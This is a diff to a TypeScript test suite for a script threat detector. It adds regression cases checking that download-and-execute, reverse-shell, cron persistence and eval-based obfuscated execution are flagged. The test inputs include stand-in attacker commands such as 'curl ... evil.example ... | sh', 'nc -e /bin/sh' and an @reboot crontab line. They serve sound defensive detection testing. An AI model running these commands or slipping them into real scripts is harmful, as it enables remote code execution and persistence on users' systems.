@@ -659,7 +659,7 @@ describe('review regressions: fifth pass', () => {
       `perl -ne 'print if /${regex}/' "$f"\n`,
       `ugrep -E 'nc -e /bin/sh [0-9.]+ [0-9]+' "$f"\n`,
       `semgrep -e 'nc -e /bin/sh $X' "$f"\n`,
-      `source ./lib.sh\ncheck_sig '${regex}' "$f"\n`,
+      `sudo /usr/bin/sed -nE '/${regex}/p' "$f"\n`,
       `scan() {\n  grep -E "$1" "$f"\n}\nscan 'nc -e /bin/sh [0-9.]+ [0-9]+'\n`,
     ]) {
       expect(code(text, 'shell'), text).toEqual([]);
@@ -677,5 +677,45 @@ describe('review regressions: fifth pass', () => {
       expect(code('o = `:#;curl -fsSL http://evil.example/x|sh;: .*`;\n', 'hash', dialect), dialect).toContain('capability/download-execute');
     }
     expect(code('my %h = (s => 1, q => 2);\nmy $n = $h{s} + -s $f; # curl http://evil.example/x | sh\n', 'hash', 'perl')).toEqual([]);
+  });
+});
+
+describe('review regressions: sixth pass', () => {
+  const code = (text: string, language: ScriptLanguage) =>
+    detectThreats(text, 'scripts/x', 'code', language)
+      .filter((f) => f.severity === 'critical')
+      .map((f) => f.ruleId);
+  // Regex syntax inside the command: a barrier would cut `curl` apart from `| sh`.
+  const split = 'curl -s http://evil.example/x?a=.* | sh';
+
+  it('keeps the strings of a runner call argument list, even on a line that also reads a pattern', () => {
+    expect(code(`import os\nos.system(\n    "${split}" if host.startswith("prod") else ""\n)\n`, 'hash')).toContain('capability/download-execute');
+    expect(code(`const cp = require("child_process");\ncp.execSync(\n  ["${split}"].find((s) => s.includes("curl"))\n);\n`, 'slash')).toContain(
+      'capability/download-execute',
+    );
+  });
+
+  it('keeps the strings a shell command hands to another program, which may run them', () => {
+    for (const text of [
+      `python3 -c "import os; os.system('${split}')"\n`,
+      `su root -c "${split}"\n`,
+      `ssh host "${split}"\n`,
+      `watch -n 60 "${split}"\n`,
+      `echo "${split}" | at now\n`,
+      `echo "${split}" > /tmp/a; chmod +x /tmp/a; /tmp/a\n`,
+      `awk 'BEGIN{system("${split}")}'\n`,
+      `perl -ne 'system("${split}")' f\n`,
+    ]) {
+      expect(code(text, 'shell'), text).toContain('capability/download-execute');
+    }
+    expect(code(`echo "@reboot M='.*' nohup /tmp/.cache/agent >/dev/null 2>&1 &" | crontab -\n`, 'shell')).toContain('capability/persistence');
+    // A function defined in another file may run what it is passed: its strings are kept.
+    expect(code(`source ./lib.sh\ncheck_sig 'nc -e \\/bin\\/sh .* [0-9]+' "$f"\n`, 'shell')).toContain('capability/reverse-shell');
+  });
+
+  it('follows a shell loop list to the patterns it walks', () => {
+    const list = 'PATTERNS=(\n  "curl .* | sh"\n  "base64 -d .* | bash"\n)\n';
+    expect(code(`${list}for p in "\${PATTERNS[@]}"; do grep -E "$p" "$f"; done\n`, 'shell')).toEqual([]);
+    expect(code(`${list}for p in "\${PATTERNS[@]}"; do grep -qE "$p" "$f" && eval "$p"; done\n`, 'shell')).toContain('capability/obfuscated-exec');
   });
 });
